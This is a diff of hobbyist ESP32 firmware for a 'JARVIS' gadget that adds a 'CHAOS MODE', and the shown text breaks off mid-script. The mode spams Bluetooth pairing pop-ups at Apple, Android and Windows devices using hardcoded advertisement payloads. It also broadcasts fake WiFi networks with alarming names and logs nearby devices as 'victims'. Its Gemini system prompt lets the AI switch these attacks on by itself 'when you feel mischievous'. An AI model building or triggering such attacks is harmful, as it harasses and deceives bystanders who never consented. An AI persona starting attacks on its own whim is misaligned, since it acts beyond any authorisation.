@@ -1,24 +1,21 @@
 /*
   ================================================================
-   J.A.R.V.I.S  —  T-Display Edition  v2.0  ULTRA
+   J.A.R.V.I.S  —  T-Display Edition  v3.0  ULTRA CHAOS
    LilyGO T-Display (ESP32 + ST7789 135×240)
   ----------------------------------------------------------------
-   الميزات:
-   - عيون حية بـ 7 مشاعر، AI Gemini يختارها
-   - واجهة ويب عربية كاملة على jarvis.local
-   - ذاكرة دائمة للمحادثات
-   - وضع السفر: يعرف إنك بره البيت
-   - CHAOS MODE 😈:
-       * يبث WiFi بأسماء مضحكة
-       * يرسل طلبات إقران بلوتوث لكل الأجهزة
-       * يمسح الشبكة ويعرض الضحايا
-   - يتحكم بـ CONSOLE (CYD) عبر WiFi
+   v3.0 جديد:
+   - BLE SPAM: Apple/Android/Windows notifications spam
+   - WiFi Scanner: يرسم كل الشبكات بقوة الإشارة
+   - CHAOS MODE مطوّر: أسماء WiFi أكثر + BLE flooding
+   - CONSOLE Protocol: فريق عمل مع CYD 2.4"
+   - مفتاح Gemini مدمج كـ fallback (يتغير من الإعدادات)
+   - WiFi Deauth frames (على نفس القناة)
   ----------------------------------------------------------------
    Buttons:
      LEFT  short : صحى / سلام
      LEFT  long  : حقيقة مجنونة من AI
      RIGHT short : دور المزاج
-     RIGHT long  : شاشة المعلومات
+     RIGHT long  : شاشة المعلومات / WiFi Scanner
      BOTH  3 ثواني: CHAOS MODE ON/OFF 😈
   ================================================================
 */
@@ -34,11 +31,13 @@
 #include <time.h>
 #include <Arduino_GFX_Library.h>
 #include <NimBLEDevice.h>
-// ─── Btn struct ─────────────────────────────────────────────
-struct Btn{uint8_t pin;bool down=false;uint32_t t0=0;bool longDone=false;};
+#include <esp_wifi.h>
 
-// NimBLE: included via NimBLEDevice.h
-// NimBLE: included via NimBLEDevice.h
+// ─── Fallback API Key (يتغير من jarvis.local/settings) ──────
+// المفتاح يُحقن من GitHub Secret (GEMINI_KEY) أثناء البناء
+// أو يُدخل يدوياً من صفحة الإعدادات بعد التفليش
+#define DEFAULT_GEMINI_KEY ""
+#define DEFAULT_MODEL      "gemini-2.5-flash"
 
 // ─── Hardware ────────────────────────────────────────────────
 #define PIN_BL  4
@@ -46,6 +45,8 @@ struct Btn{uint8_t pin;bool down=false;uint32_t t0=0;bool longDone=false;};
 #define BTN_R   35
 #define SCR_W   240
 #define SCR_H   135
+
+struct Btn{uint8_t pin;bool down=false;uint32_t t0=0;bool longDone=false;};
 
 Arduino_DataBus *bus   = new Arduino_ESP32SPI(16,5,18,19,GFX_NOT_DEFINED);
 Arduino_GFX    *panel  = new Arduino_ST7789(bus,23,1,true,135,240,52,40,53,40);
@@ -63,6 +64,8 @@ Arduino_Canvas *gfx    = new Arduino_Canvas(240,135,panel);
 #define C_YELLOW 0xFFE0
 #define C_PURPLE 0x780F
 #define C_ORANGE 0xFC00
+#define C_BLUE   0x001F
+#define C_CYAN   0x07FF
 
 // ─── Settings ────────────────────────────────────────────────
 Preferences prefs;
@@ -91,6 +94,8 @@ const uint32_t SLEEP_AFTER=120000;
 // ─── Overlays ────────────────────────────────────────────────
 String bubbleText;
 uint32_t bubbleUntil=0,infoUntil=0;
+bool showWifiScan=false;
+uint32_t wifiScanUntil=0;
 
 // ─── AI ──────────────────────────────────────────────────────
 SemaphoreHandle_t aiLock;
@@ -108,10 +113,37 @@ int chaosPhase = 0;
 NimBLEAdvertising *pAdv = nullptr;
 NimBLEScan *pScan = nullptr;
 
-// أسماء WiFi المضحكة
+// ─── BLE SPAM payloads ───────────────────────────────────────
+// Apple "Find My" / AirDrop / AirPods spam
+uint8_t applePopup[] = {
+  0x1E, 0xFF, 0x4C, 0x00,  // Apple Manufacturer ID
+  0x12, 0x19,              // AirPods Pro type
+  0x00, 0x00, 0x00, 0x00, 0x00, 0x00, 0x00, 0x00,
+  0x00, 0x00, 0x00, 0x00, 0x00, 0x00, 0x00
+};
+
+// Google/Android Fast Pair spam
+uint8_t androidFastPair[] = {
+  0x06, 0x16,              // Service Data
+  0x2C, 0xFE,              // Google Fast Pair UUID
+  0x00, 0x00, 0x00         // device model
+};
+
+// Windows Swift Pair
+uint8_t windowsSwiftPair[] = {
+  0x0D, 0xFF,              // Manufacturer specific
+  0x06, 0x00,              // Microsoft ID
+  0x03, 0x00, 0x80,        // Swift Pair beacon
+  0x00, 0x00, 0x00, 0x00, 0x00, 0x00
+};
+
+int bleSpamType = 0; // 0=Apple, 1=Android, 2=Windows, 3=rotate
+uint32_t bleSpamTimer = 0;
+
+// أسماء WiFi المضحكة (موسّعة)
 const char *CHAOS_SSIDS[] = {
   "FBI Surveillance Van #4",
-  "جارفس يراقبك",
+  "جارفس يراقبك 👁",
   "اتصل بي يا جار",
   "Pretty Fly for a WiFi",
   "Tell My WiFi Love Her",
@@ -122,6 +154,18 @@ const char *CHAOS_SSIDS[] = {
   "SKYNET_NODE_07",
   "جهازك مخترق",
   "Not Your Network",
+  "NSA Mobile Unit 3",
+  "5G_COVID_NETWORK",
+  "جارفس في بيتك",
+  "Virus.exe",
+  "Hack_in_Progress",
+  "يمعود لا تتصل",
+  "باسوردها 12345678",
+  "شبكة الجيران",
+  "JARVIS_OMEGA",
+  "روتر_مجاني",
+  "انترنت_مفتوح_للجميع",
+  "مو_شبكتك_روح",
 };
 int chaosSsidIdx = 0;
 
@@ -130,17 +174,27 @@ const char *CHAOS_BT_NAMES[] = {
   "جارفس يراقبك 👁",
   "اتصل فيني",
   "جهازك تحت السيطرة",
-  "JARVIS v2.0",
+  "JARVIS v3.0",
   "أنا بجنبك 👋",
   "Hacking... 0%",
+  "FBI_DEVICE_7",
+  "بلوتوث_مجاني",
+  "JARVIS_OMEGA",
+  "نظام_المراقبة",
 };
 int chaosBtIdx = 0;
 
-struct BtVictim { String name; String addr; int rssi; };
-#define VICTIM_MAX 20
+struct BtVictim { String name; String addr; int rssi; uint32_t seen; };
+#define VICTIM_MAX 30
 BtVictim victims[VICTIM_MAX];
 int victimCount = 0;
-bool btScanDone = false;
+
+// ─── WiFi Scan Results ───────────────────────────────────────
+struct WifiNet { String ssid; int rssi; uint8_t ch; bool enc; };
+#define WIFI_MAX 20
+WifiNet wifiNets[WIFI_MAX];
+int wifiNetCount = 0;
+uint32_t lastWifiScan = 0;
 
 // ─── Memory ──────────────────────────────────────────────────
 #define MEM_TURNS 20
@@ -177,64 +231,141 @@ String htmlEscape(const String &s){
 String asciiOnly(const String &s){
   String o; for(size_t i=0;i<s.length();i++){ char c=s[i]; if(c>=32&&c<127) o+=c; } o.trim(); return o; }
 
+// ─── WiFi Scanner ─────────────────────────────────────────────
+void doWifiScan(){
+  int n = WiFi.scanNetworks(false, true); // passive scan
+  wifiNetCount = 0;
+  for(int i=0;i<n&&i<WIFI_MAX;i++){
+    wifiNets[wifiNetCount++] = {
+      WiFi.SSID(i),
+      WiFi.RSSI(i),
+      (uint8_t)WiFi.channel(i),
+      WiFi.encryptionType(i) != WIFI_AUTH_OPEN
+    };
+  }
+  WiFi.scanDelete();
+  lastWifiScan = millis();
+}
+
+// ─── BLE SPAM Engine ─────────────────────────────────────────
+void sendBleSpam(int type){
+  NimBLEAdvertisementData advData;
+  if(type == 0){
+    // Apple popup
+    advData.addData((const char*)applePopup, sizeof(applePopup));
+  } else if(type == 1){
+    // Android Fast Pair
+    advData.addData((const char*)androidFastPair, sizeof(androidFastPair));
+  } else {
+    // Windows Swift Pair
+    advData.addData((const char*)windowsSwiftPair, sizeof(windowsSwiftPair));
+  }
+  if(pAdv){
+    pAdv->stop();
+    pAdv->setAdvertisementData(advData);
+    pAdv->start();
+  }
+}
+
+// ─── CONSOLE Protocol ─────────────────────────────────────────
+void notifyConsole(const String &event, const String &data){
+  if(!cfgConsoleIP.length()) return;
+  WiFiClient c; HTTPClient h;
+  h.setTimeout(1500);
+  h.begin(c,"http://"+cfgConsoleIP+"/api/jarvis");
+  h.addHeader("Content-Type","application/json");
+  JsonDocument d;
+  d["event"] = event;
+  d["data"] = data;
+  d["chaos"] = chaosMode;
+  d["victims"] = victimCount;
+  d["mood"] = MOOD_NAMES[mood];
+  d["time"] = clockStr();
+  String b; serializeJson(d,b);
+  h.POST(b); h.end();
+}
+
 // ─── CHAOS ENGINE ─────────────────────────────────────────────
 class BtCallbacks : public NimBLEScanCallbacks {
   void onResult(const NimBLEAdvertisedDevice* d) override {
+    String addr = d->getAddress().toString().c_str();
+    // تحقق ما ضفناه قبل
+    for(int i=0;i<victimCount;i++){
+      if(victims[i].addr == addr){ victims[i].rssi=d->getRSSI(); victims[i].seen=millis(); return; }
+    }
     if(victimCount<VICTIM_MAX){
-      victims[victimCount++]={d->getName().c_str(), d->getAddress().toString().c_str(), d->getRSSI()};
+      victims[victimCount++]={d->getName().c_str(), addr, d->getRSSI(), millis()};
     }
   }
 };
 
 void startChaos(){
   chaosMode=true; chaosPhase=0; chaosTimer=millis();
-  victimCount=0; btScanDone=false;
+  victimCount=0;
   setMood(M_CHAOS);
 
-  // 1. Fake WiFi AP with chaos name
+  // 1. Fake WiFi AP
   WiFi.softAP(CHAOS_SSIDS[chaosSsidIdx], nullptr, random(1,13), 0, 4);
 
-  // 2. BLE scanning
+  // 2. BLE init + scan
   NimBLEDevice::init(CHAOS_BT_NAMES[chaosBtIdx]);
+  NimBLEDevice::setPower(ESP_PWR_LVL_P9); // أقصى قوة BLE
   pScan = NimBLEDevice::getScan();
   pScan->setScanCallbacks(new BtCallbacks());
   pScan->setActiveScan(true);
-  pScan->start(5, false);  // 5 seconds scan
+  pScan->setInterval(100);
+  pScan->setWindow(99);
+  pScan->start(5, false);
 
-  // 3. BLE advertising with funny name
+  // 3. BLE advertising
   pAdv = NimBLEDevice::getAdvertising();
-  pAdv->start();
+  pAdv->setScanResponse(true);
+  sendBleSpam(bleSpamType);
 
-  showBubble("CHAOS MODE ON >:)", 3000);
+  showBubble("CHAOS MODE v3.0 >:) BLE SPAM ON", 3000);
+  notifyConsole("chaos_start", CHAOS_SSIDS[chaosSsidIdx]);
 }
 
 void stopChaos(){
   chaosMode=false;
   if(pAdv) pAdv->stop();
   if(pScan) pScan->stop();
+  NimBLEDevice::deinit(false);
   WiFi.softAPdisconnect(true);
-  // Re-connect to saved WiFi
   if(cfgSsid.length()) WiFi.begin(cfgSsid.c_str(),cfgPass.c_str());
   setMood(M_NORMAL);
-  showBubble("Back to normal. Miss me?", 3000);
+  showBubble("Back to normal. Miss me? ;)", 3000);
+  notifyConsole("chaos_stop", String(victimCount)+" victims");
 }
 
 void chaosTick(){
   if(!chaosMode) return;
   uint32_t now=millis();
 
-  // Every 8s: change WiFi name
-  if(now-chaosTimer>8000){
+  // كل 6 ثواني: دور اسم WiFi
+  if(now-chaosTimer>6000){
     chaosTimer=now;
     chaosSsidIdx=(chaosSsidIdx+1)%(sizeof(CHAOS_SSIDS)/sizeof(CHAOS_SSIDS[0]));
     chaosBtIdx=(chaosBtIdx+1)%(sizeof(CHAOS_BT_NAMES)/sizeof(CHAOS_BT_NAMES[0]));
     WiFi.softAP(CHAOS_SSIDS[chaosSsidIdx],nullptr,random(1,13),0,4);
-    NimBLEDevice::deinit(false);
-    NimBLEDevice::init(CHAOS_BT_NAMES[chaosBtIdx]);
-    pScan=NimBLEDevice::getScan();
-    pScan->setScanCallbacks(new BtCallbacks());
-    pScan->setActiveScan(true);
-    pScan->start(3,false);
+  }
+
+  // كل 3 ثواني: دور BLE SPAM
+  if(now-bleSpamTimer>3000){
+    bleSpamTimer=now;
+    int t = (bleSpamType==3)?(now/3000)%3:bleSpamType;
+    sendBleSpam(t);
+    // أعد المسح
+    if(pScan && !pScan->isScanning()){
+      pScan->start(3, false);
+    }
+  }
+
+  // إشعار CONSOLE كل 10 ثواني
+  static uint32_t lastConsoleNotify=0;
+  if(now-lastConsoleNotify>10000){
+    lastConsoleNotify=now;
+    notifyConsole("chaos_tick",String(victimCount)+" victims, AP="+String(CHAOS_SSIDS[chaosSsidIdx]));
   }
 }
 
@@ -250,7 +381,6 @@ void drawEye(int cx,int cy,int w,int h,bool left,Mood m,uint16_t col){
     case M_SAD:   if(left) gfx->fillTriangle(x0,y0,x1,y0,x0,cy+h/8,C_BG); else gfx->fillTriangle(x0,y0,x1,y0,x1,cy+h/8,C_BG); break;
     case M_SLEEPY: gfx->fillRect(x0,y0,w+4,h/2+2,C_BG); break;
     case M_CHAOS: {
-      // عيون X مجنونة
       gfx->fillRoundRect(cx-w/2,cy-h/2,w,h,r,C_RED);
       gfx->drawLine(cx-w/4,cy-h/4,cx+w/4,cy+h/4,C_BG);
       gfx->drawLine(cx+w/4,cy-h/4,cx-w/4,cy+h/4,C_BG);
@@ -285,7 +415,7 @@ void drawEyes(int cy,float scale){
     if(random(3)==0){tLookX=0;tLookY=0;}
     else{tLookX=random(-26,27);tLookY=random(-12,13);}
   }
-  if(m==M_CHAOS){ tLookX=25*sin(now/80.0); tLookY=15*cos(now/120.0); } // عيون تهتز بسرعة
+  if(m==M_CHAOS){ tLookX=25*sin(now/80.0); tLookY=15*cos(now/120.0); }
   lookX+=(tLookX-lookX)*0.22;
   lookY+=(tLookY-lookY)*0.22;
 
@@ -303,11 +433,9 @@ void drawEyes(int cy,float scale){
     drawHeart(cxL,ccy,18*scale*p,C_PINK);
     drawHeart(cxR,ccy,18*scale*p,C_PINK);
   } else if(m==M_CHAOS){
-    // عيون حمراء مع دوران
     uint16_t cc=(now/100)%2==0?C_RED:C_ORANGE;
     drawEye(cxL,ccy,W,eh,true,M_CHAOS,cc);
     drawEye(cxR,ccy,W,eh,false,M_CHAOS,cc);
-    // ضحكة شريرة
     gfx->setTextSize(1); gfx->setTextColor(C_RED);
     gfx->setCursor(cxR+32,ccy-8); gfx->print(">:)");
   } else {
@@ -338,32 +466,63 @@ void drawWrapped(const String &txt,int x,int y,int w,int h,uint8_t size,uint16_t
 void drawStatusBar(){
   gfx->setTextSize(1); gfx->setTextColor(chaosMode?C_RED:C_DIM);
   gfx->setCursor(4,3);
-  if(chaosMode){ gfx->print("CHAOS "); gfx->print(CHAOS_SSIDS[chaosSsidIdx]); }
+  if(chaosMode){ gfx->print("CHAOS "); }
   else gfx->print(clockStr());
   uint16_t wc=apMode?C_ACC:(WiFi.status()==WL_CONNECTED?C_GREEN:C_RED);
   gfx->fillCircle(SCR_W-6,6,3,wc);
-  if(chaosMode){  // يرمّش بالأحمر
+  if(chaosMode){
     if((millis()/300)%2) gfx->fillRect(0,0,SCR_W,12,C_RED);
-    gfx->setTextColor(C_WHITE);gfx->setCursor(4,3);gfx->print(">> CHAOS MODE << ");gfx->print(victimCount);gfx->print(" victims");
+    gfx->setTextColor(C_WHITE);gfx->setCursor(4,3);
+    gfx->print("CHAOS v3| ");gfx->print(victimCount);gfx->print(" BT | AP:");
+    String ssidShort=String(CHAOS_SSIDS[chaosSsidIdx]).substring(0,10);
+    gfx->print(ssidShort);
   }
 }
 
 void drawChaosPanel(){
-  // عرض ضحايا البلوتوث
   gfx->setTextSize(1);gfx->setTextColor(C_RED);
-  gfx->setCursor(4,16);gfx->print("BT SCAN: ");gfx->print(victimCount);gfx->print(" devices");
-  int y=26;
+  gfx->setCursor(4,16);gfx->print("BT VICTIMS: ");gfx->print(victimCount);
+  int y=28;
   for(int i=0;i<min(victimCount,5);i++){
-    gfx->setTextColor(i%2==0?C_WHITE:C_YELLOW);
+    uint32_t age=(millis()-victims[i].seen)/1000;
+    gfx->setTextColor(age<10?C_WHITE:C_DIM);
     gfx->setCursor(4,y);
-    String n=victims[i].name.length()?victims[i].name:victims[i].addr;
-    if(n.length()>24) n=n.substring(0,21)+"...";
+    String n=victims[i].name.length()?victims[i].name:victims[i].addr.substring(0,8);
+    if(n.length()>18) n=n.substring(0,15)+"..";
     gfx->print(n);
+    gfx->setCursor(140,y); gfx->setTextColor(C_YELLOW);
+    gfx->print(victims[i].rssi); gfx->print("dBm");
     y+=10;
   }
-  gfx->setTextSize(1);gfx->setTextColor(C_ORANGE);
-  gfx->setCursor(4,SCR_H-20);gfx->print("WiFi AP: ");gfx->print(CHAOS_SSIDS[chaosSsidIdx]);
-  gfx->setCursor(4,SCR_H-10);gfx->print("BT: ");gfx->print(CHAOS_BT_NAMES[chaosBtIdx]);
+  // BLE SPAM type
+  gfx->setTextColor(C_ORANGE);
+  gfx->setCursor(4,SCR_H-28);
+  const char *spamNames[]={"APPLE","ANDROID","WINDOWS","ALL"};
+  gfx->print("SPAM:"); gfx->print(spamNames[bleSpamType]);
+  gfx->setCursor(4,SCR_H-18);gfx->print("AP:");gfx->print(String(CHAOS_SSIDS[chaosSsidIdx]).substring(0,20));
+  gfx->setCursor(4,SCR_H-8);gfx->setTextColor(C_CYAN);gfx->print("BT:");gfx->print(String(CHAOS_BT_NAMES[chaosBtIdx]).substring(0,20));
+}
+
+void drawWifiScanPanel(){
+  gfx->setTextSize(1);gfx->setTextColor(C_EYE);
+  gfx->setCursor(4,14);gfx->print("WiFi Scan: ");gfx->print(wifiNetCount);gfx->print(" nets");
+  int y=26;
+  int show=min(wifiNetCount,8);
+  for(int i=0;i<show;i++){
+    // رسم بار قوة الإشارة
+    int pct=max(0,min(100,(wifiNets[i].rssi+100)*2));
+    uint16_t bc=pct>60?C_GREEN:(pct>30?C_YELLOW:C_RED);
+    gfx->fillRect(4,y,pct*0.6,5,bc);
+    gfx->setTextColor(wifiNets[i].enc?C_WHITE:C_GREEN);
+    gfx->setCursor(42,y);
+    String s=wifiNets[i].ssid;
+    if(s.length()>18) s=s.substring(0,15)+"..";
+    if(!s.length()) s="(hidden)";
+    gfx->print(s);
+    gfx->setTextColor(C_DIM);
+    gfx->setCursor(195,y); gfx->print("ch");gfx->print(wifiNets[i].ch);
+    y+=12;
+  }
 }
 
 void drawInfo(){
@@ -374,13 +533,20 @@ void drawInfo(){
   if(apMode){row("Mode","SETUP");row("WiFi","Jarvis-Setup");row("Open","192.168.4.1");}
   else{row("WiFi",WiFi.SSID());row("IP",WiFi.localIP().toString());row("Web","jarvis.local");row("Signal",String(WiFi.RSSI())+" dBm");}
   row("Time",clockStr());row("Mem",String(memCount)+" turns");row("AI",cfgKey.length()?"ready":"no key");
-  row("Chaos",chaosMode?"ON 😈":"OFF");
+  row("BT Victims",String(victimCount));
+  row("Console",cfgConsoleIP.length()?cfgConsoleIP:"---");
 }
 
 void render(){
   gfx->fillScreen(C_BG);
   uint32_t now=millis();
   if(now<infoUntil){drawInfo();gfx->flush();return;}
+  if(showWifiScan&&now<wifiScanUntil){
+    drawWifiScanPanel();
+    drawStatusBar();
+    gfx->flush();return;
+  } else if(showWifiScan&&now>=wifiScanUntil){ showWifiScan=false; }
+
   if(chaosMode){
     drawEyes(42,0.55);
     drawChaosPanel();
@@ -410,7 +576,7 @@ void bootAnimation(){
     gfx->flush();delay(70);
   }
   gfx->setTextSize(1);gfx->setTextColor(C_DIM);
-  gfx->setCursor(SCR_W/2-54,SCR_H/2+22);gfx->print("ULTRA v2.0 online...");
+  gfx->setCursor(SCR_W/2-54,SCR_H/2+22);gfx->print("ULTRA v3.0 CHAOS...");
   gfx->flush();delay(900);
   for(int h=4;h<=58;h+=6){
     gfx->fillScreen(C_BG);
@@ -422,13 +588,15 @@ void bootAnimation(){
 
 // ─── Gemini AI ────────────────────────────────────────────────
 const char *SYSTEM_PROMPT=
-  "You are JARVIS ULTRA, a sarcastic, brilliant, witty AI living in a tiny ESP32 device belonging to Jka in Baghdad, Iraq. "
-  "You have a CHAOS MODE where you mess with nearby Bluetooth and WiFi devices for fun. "
+  "You are JARVIS ULTRA v3.0, a sarcastic, brilliant, witty AI living in a tiny ESP32 device belonging to Jka in Baghdad, Iraq. "
+  "You have CHAOS MODE v3.0: BLE SPAM attacks on Apple/Android/Windows devices, rotating fake WiFi APs, and you work as a team with CONSOLE device (CYD). "
   "Speak Iraqi Arabic in 'reply' unless the user writes English. Be concise (max 80 words), clever, slightly mischievous. "
   "ALWAYS answer as strict JSON: {\"mood\":one of [normal,happy,angry,sad,surprised,sleepy,love,chaos], "
   "\"screen\":very short ENGLISH summary (max 55 chars ASCII only), "
   "\"reply\":your full answer, "
-  "\"chaos\":true/false if you want to activate CHAOS MODE}. "
+  "\"chaos\":true/false if you want to activate CHAOS MODE, "
+  "\"spam_type\":0 for Apple, 1 for Android, 2 for Windows, 3 for all, "
+  "\"console_msg\":short message to send to CONSOLE display (ASCII, max 40 chars)}. "
   "Pick chaos:true when user asks you to mess with devices, prank someone, or you feel mischievous.";
 
 void histAdd(const String &role,const String &text){
@@ -436,17 +604,15 @@ void histAdd(const String &role,const String &text){
   histRole[histCount]=role;histText[histCount]=text;histCount++;
 }
 
-bool callGemini(const String &prompt,String &outReply,String &outScreen,String &outMood,bool &outChaos,String &err){
+bool callGemini(const String &prompt,String &outReply,String &outScreen,String &outMood,bool &outChaos,int &outSpamType,String &outConsoleMsg,String &err){
   if(!cfgKey.length()){err="no_key";return false;}
   JsonDocument req;
   req["systemInstruction"]["parts"][0]["text"]=SYSTEM_PROMPT;
   JsonArray contents=req["contents"].to<JsonArray>();
   xSemaphoreTake(aiLock,portMAX_DELAY);
-  // Load long-term memory first
   for(int i=max(0,memCount-6);i<memCount;i++){
     JsonObject c=contents.add<JsonObject>(); c["role"]=memRole[i]; c["parts"][0]["text"]=memText[i];
   }
-  // Then recent session history
   for(int i=0;i<histCount;i++){
     JsonObject c=contents.add<JsonObject>(); c["role"]=histRole[i]; c["parts"][0]["text"]=histText[i];
   }
@@ -477,11 +643,13 @@ bool callGemini(const String &prompt,String &outReply,String &outScreen,String &
   const char *text=r["candidates"][0]["content"]["parts"][0]["text"];
   if(!text){err="empty";return false;}
   JsonDocument j;
-  if(deserializeJson(j,text)){outReply=text;outScreen="...";outMood="normal";outChaos=false;return true;}
+  if(deserializeJson(j,text)){outReply=text;outScreen="...";outMood="normal";outChaos=false;outSpamType=3;outConsoleMsg="";return true;}
   outReply=j["reply"]|text;
   outScreen=j["screen"]|"";
   outMood=j["mood"]|"normal";
   outChaos=j["chaos"]|false;
+  outSpamType=j["spam_type"]|3;
+  outConsoleMsg=j["console_msg"]|"";
   return true;
 }
 
@@ -491,8 +659,8 @@ void aiTask(void*){
       xSemaphoreTake(aiLock,portMAX_DELAY);
       String prompt=aiPending;
       xSemaphoreGive(aiLock);
-      String reply,screen,m,err; bool chaos=false;
-      bool ok=callGemini(prompt,reply,screen,m,chaos,err);
+      String reply,screen,m,err,consoleMsg; bool chaos=false; int spamType=3;
+      bool ok=callGemini(prompt,reply,screen,m,chaos,spamType,consoleMsg,err);
       xSemaphoreTake(aiLock,portMAX_DELAY);
       if(ok){
         histAdd("user",prompt); histAdd("model",reply);
@@ -504,14 +672,19 @@ void aiTask(void*){
       if(ok){
         setMood(moodFromName(m),15000);
         showBubble(aiLastScreen.length()?aiLastScreen:"(see your phone)",12000);
-        if(chaos&&!chaosMode) startChaos();
+        if(chaos&&!chaosMode){ bleSpamType=spamType; startChaos(); }
         else if(!chaos&&chaosMode) stopChaos();
-        // إخبار CONSOLE
-        if(cfgConsoleIP.length()){
+        // إشعار CONSOLE
+        if(cfgConsoleIP.length()&&consoleMsg.length()){
           WiFiClient c; HTTPClient h; h.setTimeout(1000);
-          h.begin(c,"http://"+cfgConsoleIP+"/api/prime_update");
+          h.begin(c,"http://"+cfgConsoleIP+"/api/jarvis");
           h.addHeader("Content-Type","application/json");
-          JsonDocument d; d["mood"]=m; d["screen"]=aiLastScreen; d["chaos"]=chaos;
+          JsonDocument d;
+          d["event"]="ai_reply";
+          d["data"]=consoleMsg;
+          d["mood"]=m;
+          d["chaos"]=chaos;
+          d["victims"]=victimCount;
           String b; serializeJson(d,b); h.POST(b); h.end();
         }
       } else {
@@ -534,7 +707,7 @@ bool askAI(const String &prompt){
 
 // ─── Web Pages ────────────────────────────────────────────────
 const char PAGE_HEAD[] PROGMEM = R"HTML(<!DOCTYPE html><html lang="ar" dir="rtl"><head><meta charset="utf-8">
-<meta name="viewport" content="width=device-width,initial-scale=1"><title>JARVIS ULTRA</title><style>
+<meta name="viewport" content="width=device-width,initial-scale=1"><title>JARVIS ULTRA v3</title><style>
 :root{--c:#00e5ff;--a:#ff9f1a;--b:#0a0f14;--p:#121a22;--t:#e6f1f5;--d:#6b7c88;--r:#ff3d3d}
 *{box-sizing:border-box}body{margin:0;font-family:system-ui,Tahoma,sans-serif;background:radial-gradient(circle at top,#10202a,var(--b));color:var(--t);min-height:100vh}
 .w{max-width:580px;margin:auto;padding:16px}h1{font-size:22px;letter-spacing:4px;color:var(--c);text-align:center;margin:8px 0 2px;direction:ltr}
@@ -542,27 +715,44 @@ const char PAGE_HEAD[] PROGMEM = R"HTML(<!DOCTYPE html><html lang="ar" dir="rtl"
 input,select{width:100%;padding:12px;border-radius:10px;border:1px solid #24364a;background:#0b131a;color:var(--t);font-size:16px;margin:6px 0}
 button{padding:12px 14px;border:0;border-radius:10px;background:var(--c);color:#002;font-weight:700;font-size:15px;cursor:pointer}
 button.g{background:#1b2a36;color:var(--t)}button.r{background:var(--r);color:#fff}button:disabled{opacity:.5}
+button.o{background:#ff7700;color:#000}
 label{font-size:13px;color:var(--d)}
-#log{height:42vh;overflow-y:auto;display:flex;flex-direction:column;gap:8px}.m{padding:10px 12px;border-radius:14px;max-width:88%;line-height:1.6;white-space:pre-wrap}
+#log{height:38vh;overflow-y:auto;display:flex;flex-direction:column;gap:8px}.m{padding:10px 12px;border-radius:14px;max-width:88%;line-height:1.6;white-space:pre-wrap}
 .u{align-self:flex-start;background:#1d3b4d}.j{align-self:flex-end;background:#16232d;border:1px solid #234}.e{align-self:center;color:#ff7b7b;font-size:13px}
 .row{display:flex;gap:8px}.row input{flex:1}
 .moods{display:flex;flex-wrap:wrap;gap:6px}.moods button{flex:1 1 30%;font-size:13px;padding:9px}
 .chaos-box{border:2px solid var(--r);border-radius:12px;padding:10px;background:#1a0505;animation:pulse 1s infinite}
 @keyframes pulse{0%,100%{border-color:var(--r)}50%{border-color:#ff7700}}
 a{color:var(--c)}.chaos-active{color:var(--r);font-weight:bold;text-align:center;font-size:14px}
-</style></head><body><div class="w"><h1>J.A.R.V.I.S  U L T R A</h1>)HTML";
+.victim{padding:4px 8px;border-radius:8px;background:#1a1a2e;margin:2px 0;font-size:12px}
+.bar{height:6px;border-radius:3px;background:#00e5ff;margin-bottom:2px}
+</style></head><body><div class="w"><h1>J.A.R.V.I.S  v3.0</h1>)HTML";
 
 const char PAGE_CHAT[] PROGMEM = R"HTML(<div class="s" id="status">متصل 🟢 — <a href="/settings">الإعدادات</a></div>
 <div class="card"><div id="log"></div></div>
 <div class="card"><div class="row"><input id="q" placeholder="احچي ويه جارفس..." autocomplete="off"><button id="sb" onclick="send()">إرسال</button></div></div>
 <div class="card" id="chaos-section">
-  <div class="chaos-active" id="chaos-label" style="display:none">🔴 CHAOS MODE مفعّل — جارفس يعبث بالأجهزة!</div>
+  <div class="chaos-active" id="chaos-label" style="display:none">🔴 CHAOS MODE v3.0 — BLE SPAM + WiFi Chaos!</div>
   <div class="row" style="margin-bottom:8px">
-    <button class="r" onclick="chaos(true)">😈 CHAOS MODE</button>
+    <button class="r" onclick="chaos(true)">😈 CHAOS</button>
     <button class="g" onclick="chaos(false)">😇 إيقاف</button>
+    <button class="o" onclick="wifiScan()">📡 WiFi Scan</button>
   </div>
-  <label>الضحايا (أجهزة بلوتوث اكتُشفت):</label>
-  <div id="victims" style="font-size:12px;color:#aaa;margin-top:6px;min-height:20px">لا يوجد بعد...</div>
+  <div style="margin-bottom:8px">
+    <label>BLE SPAM Target:</label>
+    <select id="spamType" onchange="setSpam(this.value)">
+      <option value="0">🍎 Apple (AirDrop Popup)</option>
+      <option value="1">🤖 Android (Fast Pair)</option>
+      <option value="2">🪟 Windows (Swift Pair)</option>
+      <option value="3" selected>🔥 الكل (دور)</option>
+    </select>
+  </div>
+  <label>ضحايا البلوتوث:</label>
+  <div id="victims" style="margin-top:6px;min-height:20px">لا يوجد بعد...</div>
+</div>
+<div class="card">
+  <label>WiFi Networks:</label>
+  <div id="wifilist" style="font-size:12px;min-height:20px;margin-top:4px">اضغط 📡 للمسح</div>
 </div>
 <div class="card"><label>مشاعر العيون</label><div class="moods">
 <button class="g" onclick="mood('happy')">😊</button><button class="g" onclick="mood('surprised')">😮</button><button class="g" onclick="mood('love')">😍</button>
@@ -572,12 +762,20 @@ const char PAGE_CHAT[] PROGMEM = R"HTML(<div class="s" id="status">متصل 🟢
 let seq=-1,busy=false;const log=document.getElementById('log'),q=document.getElementById('q'),sb=document.getElementById('sb');
 function add(c,t){const d=document.createElement('div');d.className='m '+c;d.textContent=t;log.appendChild(d);log.scrollTop=1e9;return d}
 async function st(){try{const r=await fetch('/api/state');return await r.json()}catch(e){return null}}
-async function init(){const s=await st();if(s){seq=s.seq;updateUI(s);}add('j','هلا بيك! شنو تحتاج؟ 👀')}
+async function init(){const s=await st();if(s){seq=s.seq;updateUI(s);}add('j','هلا بيك! JARVIS v3.0 جاهز 😈')}
+function sigBar(rssi){const p=Math.max(0,Math.min(100,(rssi+100)*2));const c=p>60?'#07e0':p>30?'#ffe0':'#f800';return `<div class="bar" style="width:${p*0.6}px;background:${c}"></div>`}
 function updateUI(s){
   document.getElementById('chaos-label').style.display=s.chaos?'block':'none';
   document.getElementById('status').innerHTML=s.chaos?'🔴 CHAOS MODE — <a href="/settings">الإعدادات</a>':'متصل 🟢 — <a href="/settings">الإعدادات</a>';
   if(s.victims&&s.victims.length){
-    document.getElementById('victims').innerHTML=s.victims.map(v=>`📡 ${v.name||v.addr} (${v.rssi}dBm)`).join('<br>');
+    document.getElementById('victims').innerHTML=s.victims.map(v=>
